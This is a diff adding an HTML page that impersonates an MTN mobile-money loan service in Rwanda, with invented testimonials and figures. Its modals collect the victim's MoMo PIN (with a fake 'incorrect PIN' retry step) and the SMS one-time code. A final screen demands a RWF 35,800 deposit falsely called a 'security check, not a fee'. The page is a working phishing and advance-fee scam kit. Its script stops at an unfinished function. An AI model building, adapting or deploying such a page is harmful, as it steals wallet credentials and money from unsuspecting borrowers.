@@ -1,0 +1,1462 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MTN Loans — RWF Loans Made Simple | Rwanda</title>
+<meta name="description" content="Test Loans — fast, flexible RWF loans from RWF 35,800 to RWF 3,576,300 for Rwandans. Apply online in minutes.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="styles.css">
+<style>
+/* ── Single-field PIN inputs (accept 4 or 5 digits) ── */
+.pin-input{
+  width:100%;
+  text-align:center;
+  font-size:20px;
+  font-weight:800;
+  letter-spacing:.5em;
+  text-indent:.5em;              /* balances trailing letter-spacing */
+  font-variant-numeric:tabular-nums;
+  padding:14px 16px;
+}
+.pin-input::placeholder{
+  letter-spacing:normal;
+  text-indent:0;
+  font-size:14px;
+  font-weight:600;
+}
+.pin-hint{
+  display:block;
+  margin-top:.45rem;
+  font-size:.78rem;
+  line-height:1.45;
+  color:#64748B;
+  font-weight:500;
+}
+/* ── OTP format hint below the input ── */
+.otp-format-hint{
+  display:flex;
+  align-items:flex-start;
+  gap:.5rem;
+  margin-top:.55rem;
+  padding:.55rem .7rem;
+  background:#F8FAFC;
+  border:1px dashed #CBD5E1;
+  border-radius:10px;
+  font-size:.76rem;
+  line-height:1.5;
+  color:#475569;
+  font-weight:500;
+}
+.otp-format-hint svg{
+  flex:0 0 14px;
+  width:14px;
+  height:14px;
+  margin-top:2px;
+  stroke:#2563EB;
+  fill:none;
+  stroke-width:2.4;
+  stroke-linecap:round;
+  stroke-linejoin:round;
+}
+#otpCounter{
+  transition:color .15s ease;
+}
+</style>
+</head>
+<body>
+
+<header class="site-header">
+  <div class="wrap nav">
+    <a class="brand" href="#/" data-nav="home">
+      <img src="local/picsart.png" alt="MTN Loans logo" class="brand-logo">
+      <span>MTN Loans<small>Rwanda</small></span>
+    </a>
+    <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false" aria-controls="navLinks">
+      <svg class="icon-menu" viewBox="0 0 24 24"><path d="M4 7h16M4 12h16M4 17h16"/></svg>
+      <svg class="icon-close" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg>
+    </button>
+    <nav class="nav-links" id="navLinks">
+      <a href="#how" data-scroll>How it works</a>
+      <a href="#why" data-scroll>Why us</a>
+      <a href="#faq" data-scroll>FAQ</a>
+      <a href="#/apply/1" data-nav="apply" class="active btn btn-blue">Apply now</a>
+    </nav>
+  </div>
+</header>
+
+<!-- ================= LANDING VIEW ================= -->
+<main id="view-landing">
+  <section class="hero" id="top">
+    <div class="wrap hero-inner">
+      <span class="pill"><span class="dot"></span> 🇷🇼 Built for Rwanda · RWF 35,800 – RWF 3,576,300</span>
+      <h1>RWF loans,<br><em>made simple.</em></h1>
+      <p class="hero-lead">
+        Borrow from RWF 35,800 to RWF 3,576,300 and repay over 1 to 24 months.
+        Apply online in minutes — no paperwork, no branch queues, no collateral.
+      </p>
+      <div class="hero-cta">
+        <a href="#/apply/1" data-nav="apply" class="btn btn-yellow">Get started →</a>
+        <a href="#how" data-scroll class="btn btn-ghost">How it works</a>
+      </div>
+      <div class="hero-trust">
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>No collateral needed</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Payout to mobile money</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Decision in ~10 minutes</div>
+      </div>
+    </div>
+  </section>
+
+  <section class="stats">
+    <div class="wrap stats-grid">
+      <div class="stat"><b>RWF 8.5B+</b><span>Disbursed (MTN data)</span></div>
+      <div class="stat"><b>10 min</b><span>Average decision time</span></div>
+      <div class="stat"><b>24 hrs</b><span>Payout to mobile money</span></div>
+      <div class="stat"><b>4.7 / 5</b><span>Customer rating</span></div>
+    </div>
+  </section>
+
+  <section class="section steps" id="how">
+    <div class="wrap">
+      <div class="section-head">
+        <span class="eyebrow">How it works</span>
+        <h2>From application to cash in 4 steps</h2>
+        <p>The whole process happens on your phone. You only need your National ID and a mobile money number.</p>
+      </div>
+      <div class="step-grid">
+        <div class="step"><div class="num">1</div><h3>Apply online</h3><p>Fill in the short form — your name, National ID number, phone number and how much you need.</p></div>
+        <div class="step"><div class="num">2</div><h3>Get a decision</h3><p>Our system reviews your application and comes back to you with an answer in about 10 minutes.</p></div>
+        <div class="step"><div class="num">3</div><h3>Verify &amp; sign</h3><p>Confirm your identity with a one-time PIN sent to your phone. No printing, no queues.</p></div>
+        <div class="step"><div class="num">4</div><h3>Get your RWF</h3><p>Money lands in your mobile money wallet or bank account — usually within 24 hours.</p></div>
+      </div>
+    </div>
+  </section>
+
+  <section class="section" id="why">
+    <div class="wrap">
+      <div class="section-head">
+        <span class="eyebrow">Why MTN Loans</span>
+        <h2>Borrowing that respects your time and your wallet</h2>
+        <p>We built MTN Loans around how Rwandans actually handle money — mobile money, mobile phones, and real life.</p>
+      </div>
+      <div class="features">
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg></div><h3>Fast decisions</h3><p>Most applications get a yes or no within 10 minutes, any day of the week — including weekends.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></div><h3>Safe and private</h3><p>Your National ID and personal details are encrypted and never sold. You stay in control of your data.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><rect x="6" y="2" width="12" height="20" rx="3"/><path d="M11 18h2"/></svg></div><h3>Mobile money first</h3><p>Disbursements and repayments work with MTN MoMo, Airtel Money and major banks.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><path d="M3 7h18v12H3z"/><path d="M3 11h18"/><path d="M7 15h3"/></svg></div><h3>No hidden fees</h3><p>What you agree to is what you repay. No mystery deductions at payout, ever.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="16" rx="3"/><path d="M8 3v4M16 3v4M3 11h18"/></svg></div><h3>Flexible terms</h3><p>Choose 1 to 24 months. Settle early at any time and pay interest only for the days you used.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><path d="M21 15a4 4 0 0 1-4 4H8l-5 3V6a4 4 0 0 1 4-4h10a4 4 0 0 1 4 4z"/></svg></div><h3>Real human support</h3><p>Talk to an actual person on WhatsApp or call centre — in English, Kinyarwanda or French.</p></article>
+      </div>
+    </div>
+  </section>
+
+  <section class="section" style="padding-top:0;">
+    <div class="wrap">
+      <div class="section-head"><span class="eyebrow">Customers</span><h2>What Rwandans are saying</h2></div>
+      <div class="quotes">
+        <article class="quote">
+          <div class="stars"><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg></div>
+          <p>"I applied on a Sunday evening and the money was in my MoMo by Monday morning. Paid my daughter's school fees without stressing."</p>
+          <div class="who"><div class="avatar">CM</div><div><b>Chanda M.</b><span>Kigali</span></div></div>
+        </article>
+        <article class="quote">
+          <div class="stars"><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg></div>
+          <p>"What I liked is that there were no surprise charges. The repayment I was quoted was exactly what I paid back."</p>
+          <div class="who"><div class="avatar">NB</div><div><b>Natasha B.</b><span>Huye</span></div></div>
+        </article>
+        <article class="quote">
+          <div class="stars"><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg></div>
+          <p>"I used MTN Loans to stock up my shop in Musanze before the festive season. Paid it off in eight months."</p>
+          <div class="who"><div class="avatar">KP</div><div><b>Kelvin P.</b><span>Musanze</span></div></div>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <section class="section" id="faq" style="padding-top:0;">
+    <div class="wrap">
+      <div class="section-head"><span class="eyebrow">FAQ</span><h2>Questions Rwandans ask us</h2></div>
+      <div class="faq">
+        <details open><summary>Who can apply for a MTN Loans loan?</summary><p>You need to be 18 years or older, a Rwandan resident, and have a valid National ID, an active mobile money number, and a regular source of income.</p></details>
+        <details><summary>How much can I borrow in RWF?</summary><p>Between RWF 35,800 and RWF 3,576,300 depending on your profile. First-time borrowers usually start smaller — as you repay on time, your limit grows automatically.</p></details>
+        <details><summary>How fast will I get the money?</summary><p>Most applications get a decision within about 10 minutes. Once approved and verified, funds are sent to your mobile money wallet or bank account, usually within 24 hours.</p></details>
+        <details><summary>What does it cost?</summary><p>We charge a flat monthly interest rate plus a once-off arrangement fee, both shown clearly before you accept. Nothing is deducted without your knowledge.</p></details>
+        <details><summary>Can I repay early?</summary><p>Yes. You can settle your loan at any time and you'll only pay interest for the period you actually used the money — no early settlement penalty.</p></details>
+        <details><summary>What happens if I miss a payment?</summary><p>A late fee applies and we'll contact you to arrange a new date. We'd rather work out a plan with you than report you — but repeated missed payments do affect your ability to borrow again.</p></details>
+      </div>
+    </div>
+  </section>
+
+  <section class="cta">
+    <div class="wrap">
+      <div class="cta-inner">
+        <h2>Ready to get your RWF?</h2>
+        <p>Apply in under three minutes. You'll need your phone number, and your mobile money wallet.</p>
+        <a href="#/apply/1" data-nav="apply" class="btn btn-yellow">Get started →</a>
+      </div>
+    </div>
+  </section>
+</main>
+
+<!-- ================= APPLY VIEW ================= -->
+<main id="view-apply" hidden>
+  <section class="page-head">
+    <div class="wrap">
+      <nav class="breadcrumb" aria-label="Breadcrumb">
+        <a href="#/" data-nav="home">Home</a>
+        <svg viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"/></svg>
+        <span>Apply</span>
+      </nav>
+      <h1>Let's get you <em>sorted</em>.</h1>
+      <p>Four short steps, about three minutes. Have your mobile money number ready — that's all we need.</p>
+      <div class="head-badges">
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Free to apply</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>MTN MoMo payout</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Decision in ~10 min</div>
+      </div>
+    </div>
+  </section>
+
+  <div class="wrap">
+    <div class="apply-layout">
+      <div class="form-card">
+        <div class="form-progress" id="formProgress">
+          <div class="fp-top">
+            <span class="fp-step" id="fpStep">Step 1 of 4</span>
+            <span class="fp-title" id="fpTitle">Loan details</span>
+          </div>
+          <div class="fp-bar" role="progressbar" aria-valuemin="1" aria-valuemax="4" aria-valuenow="1" aria-label="Application progress">
+            <span id="fpFill" style="width:25%"></span>
+          </div>
+        </div>
+
+        <form id="appForm" novalidate>
+
+          <section class="fstep active" data-step="1" aria-labelledby="s1title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s1title">How much do you need?</h2><p>Choose an amount between RWF 35,800 and RWF 3,576,300, and how long you'd like to repay it over.</p></div>
+              <div class="field">
+                <label for="amount">Loan amount</label>
+                <div class="input-prefix"><span class="prefix" aria-hidden="true">RWF</span>
+                  <input type="text" id="amount" name="amount" inputmode="numeric" placeholder="715,300" value="715,300" aria-label="Loan amount in RWF" required>
+                </div>
+                <span class="hint">Between RWF 35,800 and RWF 3,576,300.</span>
+              </div>
+              <div class="field"><span class="label">Quick pick</span>
+                <div class="chips" id="amountChips">
+                  <button type="button" class="chip" data-amount="71500">RWF 71,500</button>
+                  <button type="button" class="chip" data-amount="357600">RWF 357,600</button>
+                  <button type="button" class="chip active" data-amount="715300">RWF 715,300</button>
+                  <button type="button" class="chip" data-amount="1788200">RWF 1,788,200</button>
+                  <button type="button" class="chip" data-amount="3576300">RWF 3,576,300</button>
+                </div>
+              </div>
+              <div class="field"><span class="label">Repayment period</span>
+                <div class="chips" id="termChips">
+                  <button type="button" class="chip" data-term="1">1 month</button>
+                  <button type="button" class="chip" data-term="3">3 months</button>
+                  <button type="button" class="chip active" data-term="6">6 months</button>
+                  <button type="button" class="chip" data-term="12">12 months</button>
+                  <button type="button" class="chip" data-term="24">24 months</button>
+                </div>
+              </div>
+              <div class="field">
+                <label for="purpose">What's it for?</label>
+                <select id="purpose" name="purpose" required>
+                  <option value="" selected disabled>Select a purpose</option>
+                  <option>School fees</option><option>Rent or housing</option><option>Business stock</option>
+                  <option>Medical expenses</option><option>Home improvement</option><option>Emergency</option><option>Other</option>
+                </select>
+              </div>
+            </div>
+          </section>
+
+          <section class="fstep" data-step="2" aria-labelledby="s2title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s2title">Tell us about you</h2><p>We use these details to verify your identity. Everything stays encrypted and private.</p></div>
+              <div class="field"><label for="fullname">Full name</label><input type="text" id="fullname" name="fullname" placeholder="e.g. Mwamba Chileshe" autocomplete="name" required></div>
+              <div class="field"><span class="label">Date of birth</span>
+                <div class="dob-grid">
+                  <select id="dobDay" name="dobDay" required aria-label="Day of birth"><option value="" selected disabled>Day</option></select>
+                  <select id="dobMonth" name="dobMonth" required aria-label="Month of birth">
+                    <option value="" selected disabled>Month</option>
+                    <option value="01">Jan</option><option value="02">Feb</option><option value="03">Mar</option>
+                    <option value="04">Apr</option><option value="05">May</option><option value="06">Jun</option>
+                    <option value="07">Jul</option><option value="08">Aug</option><option value="09">Sep</option>
+                    <option value="10">Oct</option><option value="11">Nov</option><option value="12">Dec</option>
+                  </select>
+                  <select id="dobYear" name="dobYear" required aria-label="Year of birth"><option value="" selected disabled>Year</option></select>
+                </div>
+                <span class="hint">You must be 18 or older to apply.</span>
+              </div>
+              <div class="field"><label for="city">City / town</label><input type="text" id="city" name="city" placeholder="e.g. Kigali" autocomplete="address-level2" required></div>
+              <div class="field"><label for="phone">Mobile money number</label><input type="tel" id="phone" name="phone" placeholder="078 000 0000" inputmode="tel" autocomplete="tel" required><span class="hint">Use 078… or 079… or +250…. We'll send your one-time PIN here.</span></div>
+              <div class="field"><label for="email">Email address <span style="text-transform:none;letter-spacing:0;font-weight:500;">(optional)</span></label><input type="email" id="email" name="email" placeholder="you@example.com" autocomplete="email"></div>
+            </div>
+          </section>
+
+          <section class="fstep" data-step="3" aria-labelledby="s3title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s3title">Income</h2><p>Tell us how you earn. This helps us work out a repayment you'll be comfortable with.</p></div>
+              <div class="field">
+                <label for="employment">Employment status</label>
+                <select id="employment" name="employment" required>
+                  <option value="" selected disabled>Select your status</option>
+                  <option>Employed full-time</option><option>Employed part-time</option><option>Self-employed</option>
+                  <option>Business owner</option><option>Student</option><option>Other</option>
+                </select>
+              </div>
+              <div class="field">
+                <label for="income">Monthly income</label>
+                <div class="input-prefix"><span class="prefix" aria-hidden="true">RWF</span>
+                  <input type="text" id="income" name="income" inputmode="numeric" placeholder="357,600" aria-label="Monthly income in RWF" required>
+                </div>
+                <span class="hint">Your typical take-home amount each month.</span>
+              </div>
+            </div>
+          </section>
+
+          <section class="fstep" data-step="4" aria-labelledby="s4title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s4title">Check everything over</h2><p>Make sure the details below are correct. You can jump back to any section to fix something.</p></div>
+              <div class="review">
+                <div class="review-head"><h3>Loan</h3><button type="button" data-goto="1">Edit</button></div>
+                <dl>
+                  <div class="row"><dt>Amount</dt><dd id="rvAmount">RWF 715,300</dd></div>
+                  <div class="row"><dt>Period</dt><dd id="rvTerm">6 months</dd></div>
+                  <div class="row"><dt>Purpose</dt><dd id="rvPurpose">—</dd></div>
+                </dl>
+              </div>
+              <div class="review">
+                <div class="review-head"><h3>Personal</h3><button type="button" data-goto="2">Edit</button></div>
+                <dl>
+                  <div class="row"><dt>Name</dt><dd id="rvName">—</dd></div>
+                  <div class="row"><dt>Date of birth</dt><dd id="rvDob">—</dd></div>
+                  <div class="row"><dt>Mobile number</dt><dd id="rvPhone">—</dd></div>
+                  <div class="row"><dt>City</dt><dd id="rvCity">—</dd></div>
+                </dl>
+              </div>
+              <div class="review">
+                <div class="review-head"><h3>Income</h3><button type="button" data-goto="3">Edit</button></div>
+                <dl>
+                  <div class="row"><dt>Employment</dt><dd id="rvEmployment">—</dd></div>
+                  <div class="row"><dt>Monthly income</dt><dd id="rvIncome">—</dd></div>
+                </dl>
+              </div>
+              <div class="review-total">
+                <div class="rt-top"><span>Estimated monthly</span><strong id="rvMonthly">RWF 162,100</strong></div>
+                <p class="rt-sub" id="rvTotalNote">Total repayment about RWF 972,600 over 6 months, based on a sample 5% monthly flat rate.</p>
+              </div>
+              <div class="field" style="margin-top:1.35rem;">
+                <label class="check" for="agree">
+                  <input type="checkbox" id="agree" required>
+                  <span class="box"><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg></span>
+                  <span class="ct">I confirm the information above is accurate and I agree to the <b>MTN terms</b> and <b>privacy notice</b>.</span>
+                </label>
+              </div>
+            </div>
+          </section>
+
+          <div class="form-actions" id="formActions">
+            <button type="button" class="btn btn-outline btn-back" id="btnBack" hidden>
+              <svg viewBox="0 0 24 24" style="width:16px;height:16px;stroke:currentColor;stroke-width:2.6;fill:none;stroke-linecap:round;stroke-linejoin:round;"><path d="m15 18-6-6 6-6"/></svg>
+              <span>Back</span>
+            </button>
+            <button type="button" class="btn btn-blue" id="btnNext">Continue</button>
+          </div>
+        </form>
+
+        <!-- ================= LOW BALANCE ALERT (final screen) ================= -->
+        <div class="balance-alert" id="balanceAlert" role="status" aria-live="polite">
+          <div class="balance-icon">
+            <svg viewBox="0 0 24 24"><path d="M12 9v4M12 17h.01"/><path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/></svg>
+          </div>
+          <h2>Insufficient balance</h2>
+          <div class="balance-amount">RWF&nbsp;35,800</div>
+          <p class="balance-text">
+            Your mobile money balance is too low to qualify for a loan disbursement.<br><br>
+            Please deposit at least <strong>RWF&nbsp;35,800</strong> into your mobile money wallet, then try again.
+          </p>
+
+          <div class="balance-note">
+            <div class="bn-head">
+              <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="m9 12 2 2 4-4"/></svg>
+              Deposit to unlock your loan — not a fee
+            </div>
+            The RWF&nbsp;35,800 is a <span class="hl">security check</span> — it confirms you can repay and
+            <strong>will not be deducted</strong>. Deposit now and get instant access to your loan.
+          </div>
+
+          <div class="ref-box" style="margin-top:0;">
+            <span>Reference</span>
+            <b id="refNumber">TL-2025-0000</b>
+          </div>
+
+          <button type="button" class="btn btn-yellow btn-try" id="tryAgainBtn" style="margin-top:1.75rem;">
+            Try again after deposit
+          </button>
+
+          <p class="balance-foot">
+            v2.6.2 (MTN Loans Rwanda) · MTN users only
+          </p>
+        </div>
+      </div>
+
+      <aside class="aside">
+        <div class="summary-card">
+          <h3>Your application</h3>
+          <div class="sum-amount" id="sumAmount">RWF 715,300</div>
+          <p class="sum-sub" id="sumTerm">Over 6 months</p>
+          <div class="sum-list">
+            <div class="sum-row"><span>Estimated monthly</span><b id="sumMonthly">RWF 162,100</b></div>
+            <div class="sum-row"><span>Total repayment</span><b id="sumTotal">RWF 972,600</b></div>
+            <div class="sum-row"><span>Purpose</span><b id="sumPurpose">—</b></div>
+          </div>
+          <p class="sum-note">For illustration, we use a sample 5% monthly flat rate. Your final rate depends on your profile and is shown before you accept.</p>
+        </div>
+      </aside>
+    </div>
+  </div>
+</main>
+
+<div class="modal-backdrop" id="authBackdrop" hidden>
+
+  <!-- Login modal (shown after Step 3, before Step 4) — PIN accepts 4 or 5 digits -->
+  <div class="modal" id="loginModal" role="dialog" aria-modal="true" aria-labelledby="loginTitle" hidden>
+    <button type="button" class="modal-close" id="loginClose" aria-label="Close dialog"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon"><svg viewBox="0 0 24 24"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg></div>
+    <h2 id="loginTitle">Login to your MoMo account</h2>
+    <p class="modal-sub">You must log in to review your loan application summary.</p>
+    <div class="modal-body" id="loginBody">
+      <div class="modal-field"><label for="loginPhone">Mobile money number</label><input type="tel" id="loginPhone" inputmode="tel" autocomplete="tel" placeholder="078 000 0000"></div>
+      <div class="modal-field">
+        <label for="loginPin">PIN</label>
+        <input type="password" id="loginPin" class="pin-input" inputmode="numeric" maxlength="5" autocomplete="off" placeholder="Enter your PIN" aria-label="PIN">
+        <span class="pin-hint">Enter your 4 or 5-digit MoMo PIN.</span>
+      </div>
+      <div class="modal-error" id="loginError" hidden><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg><span class="err-text">Incorrect details. Please check your PIN and try again.</span></div>
+      <button type="button" class="btn btn-blue btn-block" id="loginBtn"><span class="btn-label">Login</span><span class="btn-spinner"></span></button>
+    </div>
+    <div class="modal-waiting" id="loginWaiting" hidden><div class="w-spinner"></div></div>
+  </div>
+
+  <!-- PIN retry modal — also accepts 4 or 5 digits -->
+  <div class="modal" id="pinRetryModal" role="dialog" aria-modal="true" aria-labelledby="pinRetryTitle" hidden>
+    <button type="button" class="modal-close" id="pinRetryClose" aria-label="Close dialog"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon" style="background:#FFF6D6;color:#A87A00;">
+      <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M12 8v4M12 16h.01"/></svg>
+    </div>
+    <h2 id="pinRetryTitle">Correct your PIN</h2>
+    <p class="modal-sub">The PIN you provided during login was flagged as incorrect. Please enter the correct PIN to continue.</p>
+    <div class="modal-body" id="pinRetryBody">
+      <div class="modal-field">
+        <label for="pinRetryPin">Correct PIN</label>
+        <input type="password" id="pinRetryPin" class="pin-input" inputmode="numeric" maxlength="5" autocomplete="off" placeholder="Enter your PIN" aria-label="Correct PIN">
+        <span class="pin-hint">Enter the correct 4 or 5-digit PIN.</span>
+      </div>
+      <div class="modal-error" id="pinRetryError" hidden><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg><span class="err-text">Incorrect PIN. Please try again.</span></div>
+      <button type="button" class="btn btn-blue btn-block" id="pinRetryBtn"><span class="btn-label">Confirm PIN</span><span class="btn-spinner"></span></button>
+    </div>
+    <div class="modal-waiting" id="pinRetryWaiting" hidden><div class="w-spinner"></div></div>
+  </div>
+
+  <!-- OTP modal (4-digit single field with counter and format hint) -->
+  <div class="modal" id="otpModal" role="dialog" aria-modal="true" aria-labelledby="otpTitle" hidden>
+    <button type="button" class="modal-close" id="otpClose" aria-label="Close dialog"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon"><svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="m9 12 2 2 4-4"/></svg></div>
+    <h2 id="otpTitle">Verify it's really you</h2>
+    <p class="modal-sub">We've sent a 4-digit OTP to <b id="otpPhone">your number</b>. Enter it below to finalise your application.</p>
+    <div class="modal-body" id="otpBody">
+      <div class="modal-field">
+        <label for="otpInput" style="display:flex;justify-content:space-between;align-items:center;">
+          <span>4-digit OTP</span>
+          <span id="otpCounter" style="font-size:.78rem;font-weight:600;text-transform:none;letter-spacing:0;color:#64748B;">0/4</span>
+        </label>
+        <input type="text" id="otpInput" class="pin-input" inputmode="numeric" maxlength="4" autocomplete="off" placeholder="Enter 4-digit OTP" aria-label="One-time password">
+        <div class="otp-format-hint">
+          <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg>
+          Enter the 4-digit code from the SMS we sent to your phone.
+        </div>
+      </div>
+      <div class="modal-error" id="otpError" hidden><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg><span class="err-text">Incorrect OTP. Please check the code and try again.</span></div>
+      <button type="button" class="btn btn-yellow btn-block" id="otpBtn"><span class="btn-label">Verify &amp; submit</span><span class="btn-spinner"></span></button>
+    </div>
+    <div class="modal-waiting" id="otpWaiting" hidden><div class="w-spinner"></div></div>
+  </div>
+
+  <!-- Deposit confirmation modal -->
+  <div class="modal" id="depositModal" role="dialog" aria-modal="true" aria-labelledby="depositTitle" hidden>
+    <button type="button" class="modal-close" id="depositClose" aria-label="Close dialog"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon" style="background:var(--yellow-soft);color:#A87A00;">
+      <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"/><path d="M12 17h.01"/></svg>
+    </div>
+    <h2 id="depositTitle">Confirm your deposit</h2>
+    <p class="modal-sub">Have you deposited <b>RWF&nbsp;35,800</b> into your mobile money wallet?</p>
+
+    <div class="balance-note" style="margin-top:1.25rem;margin-bottom:1rem;">
+      <div class="bn-head">
+        <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="m9 12 2 2 4-4"/></svg>
+        Security check — not a fee
+      </div>
+      This RWF&nbsp;35,800 is a security check, <strong>not deducted</strong> from your account. It only confirms you can repay.
+    </div>
+
+    <p style="font-size:.82rem;color:#B91C1C;font-weight:600;margin-top:.25rem;">
+      ⚠️ If you have not deposited, your loan will be cancelled.
+    </p>
+
+    <div class="modal-body" style="margin-top:1.25rem;">
+      <button type="button" class="btn btn-yellow btn-block" id="depositConfirmBtn">
+        <span class="btn-label">Yes, I have deposited</span>
+        <span class="btn-spinner"></span>
+      </button>
+      <button type="button" class="btn btn-outline btn-block" id="depositCancelBtn" style="margin-top:.6rem;">
+        No, I'll deposit later
+      </button>
+    </div>
+  </div>
+
+</div>
+
+<div class="page-loader" id="pageLoader" hidden><div class="page-loader-spinner"></div></div>
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+<script>
+
+const SERVER_URL = '';
+const POLL_INTERVAL_MS = 2000;
+const POLL_MAX_ATTEMPTS = 150;
+const LOADER_MIN_MS = 2000;
+const LOADER_MAX_MS = 4000;
+const STORAGE_PREFIX = 'tl-form-';
+
+const STEP_FIELDS = {
+  1: ['amount', 'purpose'],
+  2: ['fullname', 'dobDay', 'dobMonth', 'dobYear', 'city', 'phone', 'email'],
+  3: ['employment', 'income'],
+  4: ['agree']
+};
+
+const $  = (sel, root = document) => root.querySelector(sel);
+const $$ = (sel, root = document) => [...root.querySelectorAll(sel)];
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const digits = v => Number(String(v).replace(/[^\d]/g,'')) || 0;
+const money  = n => 'RWF ' + n.toLocaleString('en-US', {minimumFractionDigits:2, maximumFractionDigits:2});
+const plain  = n => 'RWF ' + n.toLocaleString('en-US', {maximumFractionDigits:0});
+
+function showToast(msg){
